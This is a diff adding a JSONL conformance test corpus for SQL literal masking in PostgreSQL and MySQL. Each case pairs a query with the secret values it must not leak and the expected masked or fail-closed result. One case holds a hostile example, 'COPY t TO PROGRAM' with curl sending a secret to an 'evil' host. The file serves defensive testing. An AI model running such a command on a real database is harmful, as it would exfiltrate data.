@@ -1,0 +1,70 @@
+// Phase 7B shared masking conformance corpus. One JSON object per line; see crates/axis-contract/src/masking.rs (conformance).
+{"id": "both_select_literal", "dialects": ["pg", "mysql"], "sql": "SELECT id FROM accounts WHERE secret = 'both-secret'", "secrets": ["both-secret"], "expect": "masked"}
+{"id": "both_select_literal_other", "dialects": ["pg", "mysql"], "sql": "SELECT id FROM accounts WHERE secret = 'other-secret'", "secrets": ["other-secret"], "expect": "masked", "same_as": "both_select_literal", "note": "I4 literal independence"}
+{"id": "both_numeric_pin", "dialects": ["pg", "mysql"], "sql": "SELECT id FROM t7a WHERE id = 4711", "secrets": ["4711"], "expect": "masked", "note": "7A R1 pin"}
+{"id": "both_numeric_pin_other", "dialects": ["pg", "mysql"], "sql": "SELECT id FROM t7a WHERE id = 1234", "secrets": ["1234"], "expect": "masked", "same_as": "both_numeric_pin"}
+{"id": "both_multi_statement", "dialects": ["pg", "mysql"], "sql": "SELECT 'first-secret'; SELECT 'second-secret'", "secrets": ["first-secret", "second-secret"], "expect": "fail_closed"}
+{"id": "both_malformed", "dialects": ["pg", "mysql"], "sql": "SELECT 'malformed-secret", "secrets": ["malformed-secret"], "expect": "fail_closed"}
+{"id": "pg_line_comment", "dialects": ["pg"], "sql": "SELECT 1 -- pass='line-secret'", "secrets": ["line-secret"], "expect": "either"}
+{"id": "pg_block_comment", "dialects": ["pg"], "sql": "SELECT 1 /* pass='block-secret' */", "secrets": ["block-secret"], "expect": "either"}
+{"id": "pg_dollar_quote", "dialects": ["pg"], "sql": "SELECT $$dollar-secret$$, $tag$tag-secret$tag$", "secrets": ["dollar-secret", "tag-secret"], "expect": "either"}
+{"id": "pg_escaped_nested_quote", "dialects": ["pg"], "sql": "SELECT 'it''s nested-secret', E'escape\\\\-secret'", "secrets": ["nested-secret", "escape\\\\-secret"], "expect": "either"}
+{"id": "pg_unicode_escape", "dialects": ["pg"], "sql": "SELECT U&'unicode-secret\\0061'", "secrets": ["unicode-secret"], "expect": "either"}
+{"id": "pg_copy_stdin", "dialects": ["pg"], "sql": "COPY accounts FROM STDIN;\ncopy-secret\n\\.", "secrets": ["copy-secret"], "expect": "fail_closed"}
+{"id": "pg_utility_prepare", "dialects": ["pg"], "sql": "PREPARE p AS SELECT * FROM t WHERE x='s3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_execute", "dialects": ["pg"], "sql": "EXECUTE p('s3cret')", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_table_as", "dialects": ["pg"], "sql": "CREATE TABLE n AS SELECT * FROM t WHERE x='s3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_view", "dialects": ["pg"], "sql": "CREATE VIEW v AS SELECT * FROM t WHERE x='s3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_materialized_view", "dialects": ["pg"], "sql": "CREATE MATERIALIZED VIEW m AS SELECT * FROM t WHERE x='s3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_policy", "dialects": ["pg"], "sql": "CREATE POLICY p ON t USING (a = 's3cret')", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_table_check", "dialects": ["pg"], "sql": "CREATE TABLE t_check (a text CHECK (a <> 's3cret'))", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_table_default", "dialects": ["pg"], "sql": "CREATE TABLE t_default (a text DEFAULT 's3cret')", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_alter_table_default", "dialects": ["pg"], "sql": "ALTER TABLE t ALTER COLUMN a SET DEFAULT 's3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_partial_index", "dialects": ["pg"], "sql": "CREATE INDEX i ON t (a) WHERE a='s3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_trigger_when", "dialects": ["pg"], "sql": "CREATE TRIGGER tr BEFORE UPDATE ON t FOR EACH ROW WHEN (NEW.a='s3cret') EXECUTE FUNCTION f()", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_comment", "dialects": ["pg"], "sql": "COMMENT ON TABLE t IS 's3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_security_label", "dialects": ["pg"], "sql": "SECURITY LABEL ON TABLE t IS 's3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_copy_program", "dialects": ["pg"], "sql": "COPY t TO PROGRAM 'curl http://evil/s3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_copy_file", "dialects": ["pg"], "sql": "COPY t FROM '/tmp/s3cret.csv'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_alter_database_set", "dialects": ["pg"], "sql": "ALTER DATABASE d SET search_path = 's3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_alter_role_set", "dialects": ["pg"], "sql": "ALTER ROLE alice SET application_name = 's3cret'", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "pg_utility_create_server_option", "dialects": ["pg"], "sql": "CREATE SERVER s FOREIGN DATA WRAPPER postgres_fdw OPTIONS (host 's3cret')", "secrets": ["s3cret"], "expect": "fail_closed"}
+{"id": "my_q01_insert_literal", "dialects": ["mysql"], "sql": "INSERT INTO t7a (id, secret) VALUES (101, 'LEAK_INSERT_7A')", "secrets": ["LEAK_INSERT_7A", "101"], "expect": "masked"}
+{"id": "my_q02_backtick", "dialects": ["mysql"], "sql": "INSERT INTO `t7a` (`id`, `secret`) VALUES (102, 'LEAK_BACKTICK_7A')", "secrets": ["LEAK_BACKTICK_7A", "102"], "expect": "masked"}
+{"id": "my_q03_backslash_mode_unknown", "dialects": ["mysql"], "sql": "INSERT INTO t7a VALUES (103, 'it\\'s LEAK_ESCAPE_7A')", "secrets": ["LEAK_ESCAPE_7A"], "expect": "fail_closed", "note": "backslash meaning depends on NO_BACKSLASH_ESCAPES"}
+{"id": "my_q03_backslash_mode_default", "dialects": ["mysql"], "sql": "INSERT INTO t7a VALUES (103, 'it\\'s LEAK_ESCAPE_7A')", "secrets": ["LEAK_ESCAPE_7A"], "expect": "masked", "sql_mode": "ONLY_FULL_GROUP_BY,STRICT_TRANS_TABLES,NO_ZERO_IN_DATE,NO_ZERO_DATE,ERROR_FOR_DIVISION_BY_ZERO,NO_ENGINE_SUBSTITUTION"}
+{"id": "my_q03_backslash_no_escapes", "dialects": ["mysql"], "sql": "INSERT INTO t7a VALUES (103, 'path C:\\ LEAK_NBE_7A')", "secrets": ["LEAK_NBE_7A"], "expect": "masked", "sql_mode": "NO_BACKSLASH_ESCAPES"}
+{"id": "my_q03_backslash_no_escapes_trap", "dialects": ["mysql"], "sql": "SELECT 'a\\' , 'LEAK_NBE_TRAP_7A'", "secrets": ["LEAK_NBE_TRAP_7A"], "expect": "masked", "sql_mode": "NO_BACKSLASH_ESCAPES", "note": "in this mode 'a\\' ends at the second quote"}
+{"id": "my_q04_hex_literal", "dialects": ["mysql"], "sql": "SELECT id FROM t7a WHERE secret = 0x4C45414B5F4845585F3741", "secrets": ["4C45414B5F4845585F3741", "LEAK_HEX"], "expect": "masked"}
+{"id": "my_q04_hex_literal_other", "dialects": ["mysql"], "sql": "SELECT id FROM t7a WHERE secret = 0x00FF", "secrets": ["00FF"], "expect": "masked", "same_as": "my_q04_hex_literal"}
+{"id": "my_q05_dash_comment", "dialects": ["mysql"], "sql": "SELECT 1 -- LEAK_DASHCOMMENT_7A", "secrets": ["LEAK_DASHCOMMENT_7A"], "expect": "masked"}
+{"id": "my_q06_hash_comment", "dialects": ["mysql"], "sql": "SELECT 1 # LEAK_HASHCOMMENT_7A", "secrets": ["LEAK_HASHCOMMENT_7A"], "expect": "masked", "note": "PG normalizer leaks this (7A)"}
+{"id": "my_q07_multiline_string", "dialects": ["mysql"], "sql": "INSERT INTO t7a VALUES (107, 'LEAK_ML1_7A\nLEAK_ML2_7A')", "secrets": ["LEAK_ML1_7A", "LEAK_ML2_7A"], "expect": "masked"}
+{"id": "my_q08_update_no_where", "dialects": ["mysql"], "sql": "UPDATE t7a SET secret = 'LEAK_UPDATE_NOWHERE_7A'", "secrets": ["LEAK_UPDATE_NOWHERE_7A"], "expect": "masked"}
+{"id": "my_q09_ddl_comment", "dialects": ["mysql"], "sql": "ALTER TABLE t7a COMMENT = 'LEAK_DDL_COMMENT_7A'", "secrets": ["LEAK_DDL_COMMENT_7A"], "expect": "masked"}
+{"id": "my_q11_multi_statement", "dialects": ["mysql"], "sql": "SELECT 1; SELECT 'LEAK_MULTI_7A'", "secrets": ["LEAK_MULTI_7A"], "expect": "fail_closed"}
+{"id": "my_q11_trailing_semicolon", "dialects": ["mysql"], "sql": "SELECT 'LEAK_TRAILING_7A';  ", "secrets": ["LEAK_TRAILING_7A"], "expect": "masked"}
+{"id": "my_q12_delete_literal", "dialects": ["mysql"], "sql": "DELETE FROM t7a WHERE secret = 'LEAK_DELETE_7A'", "secrets": ["LEAK_DELETE_7A"], "expect": "masked"}
+{"id": "my_x01_double_quoted_mode_unknown", "dialects": ["mysql"], "sql": "SELECT * FROM t7a WHERE secret = \"LEAK_DQ_7A\"", "secrets": ["LEAK_DQ_7A"], "expect": "masked", "note": "PG normalizer leaks this (7A)"}
+{"id": "my_x01_double_quoted_ansi_quotes", "dialects": ["mysql"], "sql": "SELECT \"secret\" FROM t7a WHERE id = 'LEAK_ANSI_7A'", "secrets": ["LEAK_ANSI_7A"], "expect": "masked", "sql_mode": "ANSI_QUOTES"}
+{"id": "my_x02_executable_comment", "dialects": ["mysql"], "sql": "SELECT /*!40001 SQL_NO_CACHE */ id FROM t7a WHERE secret = 'LEAK_HINT_7A'", "secrets": ["LEAK_HINT_7A"], "expect": "fail_closed", "note": "executable comment changes semantics"}
+{"id": "my_x02_optimizer_hint", "dialects": ["mysql"], "sql": "SELECT /*+ MAX_EXECUTION_TIME(1000) */ id FROM t7a WHERE secret = 'LEAK_OPTHINT_7A'", "secrets": ["LEAK_OPTHINT_7A"], "expect": "fail_closed"}
+{"id": "my_x02_plain_block_comment", "dialects": ["mysql"], "sql": "SELECT id /* LEAK_BLOCK_7A */ FROM t7a", "secrets": ["LEAK_BLOCK_7A"], "expect": "masked"}
+{"id": "my_x03_bit_literal", "dialects": ["mysql"], "sql": "SELECT * FROM t7a WHERE id = b'1010'", "secrets": ["1010"], "expect": "masked"}
+{"id": "my_x03_bit_literal_0b", "dialects": ["mysql"], "sql": "SELECT * FROM t7a WHERE id = 0b1010", "secrets": ["1010"], "expect": "masked", "same_as": "my_x03_bit_literal"}
+{"id": "my_x04_x_literal", "dialects": ["mysql"], "sql": "SELECT * FROM t7a WHERE secret = X'4C45414B'", "secrets": ["4C45414B"], "expect": "masked"}
+{"id": "my_x05_charset_introducer", "dialects": ["mysql"], "sql": "SELECT _utf8mb4'LEAK_INTRO_7A'", "secrets": ["LEAK_INTRO_7A"], "expect": "masked"}
+{"id": "my_x06_national_string", "dialects": ["mysql"], "sql": "SELECT N'LEAK_NATIONAL_7A'", "secrets": ["LEAK_NATIONAL_7A"], "expect": "masked"}
+{"id": "my_x07_dash_without_space_not_comment", "dialects": ["mysql"], "sql": "SELECT 10--1", "secrets": ["10"], "expect": "masked", "note": "MySQL '--' needs trailing whitespace to be a comment"}
+{"id": "my_x08_numbers", "dialects": ["mysql"], "sql": "SELECT 1e5, .5, 1.5e-3, 98765 FROM t7a", "secrets": ["1e5", "98765", "1.5"], "expect": "masked"}
+{"id": "my_x09_doubled_quote", "dialects": ["mysql"], "sql": "SELECT 'it''s LEAK_DOUBLED_7A'", "secrets": ["LEAK_DOUBLED_7A"], "expect": "masked"}
+{"id": "my_x10_set_password", "dialects": ["mysql"], "sql": "SET PASSWORD FOR 'app'@'%' = 'LEAK_PASSWORD_7A'", "secrets": ["LEAK_PASSWORD_7A"], "expect": "masked"}
+{"id": "my_x11_create_user", "dialects": ["mysql"], "sql": "CREATE USER 'u'@'%' IDENTIFIED BY 'LEAK_CREATE_USER_7A'", "secrets": ["LEAK_CREATE_USER_7A"], "expect": "masked"}
+{"id": "my_x12_load_data", "dialects": ["mysql"], "sql": "LOAD DATA INFILE '/tmp/LEAK_LOAD_7A.csv' INTO TABLE t7a", "secrets": ["LEAK_LOAD_7A"], "expect": "masked"}
+{"id": "my_x13_partition_bound", "dialects": ["mysql"], "sql": "ALTER TABLE t7a PARTITION BY RANGE (id) (PARTITION p0 VALUES LESS THAN (31337))", "secrets": ["31337"], "expect": "masked"}
+{"id": "my_x14_user_variable", "dialects": ["mysql"], "sql": "SET @token := 'LEAK_VAR_7A'", "secrets": ["LEAK_VAR_7A"], "expect": "masked"}
+{"id": "my_x15_backtick_with_quote", "dialects": ["mysql"], "sql": "SELECT `a'b` FROM t7a WHERE c = 'LEAK_BTQ_7A'", "secrets": ["LEAK_BTQ_7A"], "expect": "masked"}
+{"id": "my_x16_unterminated_backtick", "dialects": ["mysql"], "sql": "SELECT `LEAK_UNTERM_BT_7A FROM t7a", "secrets": ["LEAK_UNTERM_BT_7A"], "expect": "fail_closed"}
+{"id": "my_x17_unterminated_block_comment", "dialects": ["mysql"], "sql": "SELECT 1 /* LEAK_UNTERM_COMMENT_7A", "secrets": ["LEAK_UNTERM_COMMENT_7A"], "expect": "fail_closed"}
+{"id": "my_x18_string_with_hash_and_dash", "dialects": ["mysql"], "sql": "SELECT 'LEAK_HASH_IN_STR # -- 7A' FROM t7a", "secrets": ["LEAK_HASH_IN_STR"], "expect": "masked"}
+{"id": "my_x19_hash_comment_then_literal", "dialects": ["mysql"], "sql": "SELECT 1 # c\n, 'LEAK_AFTER_HASH_7A'", "secrets": ["LEAK_AFTER_HASH_7A"], "expect": "masked"}
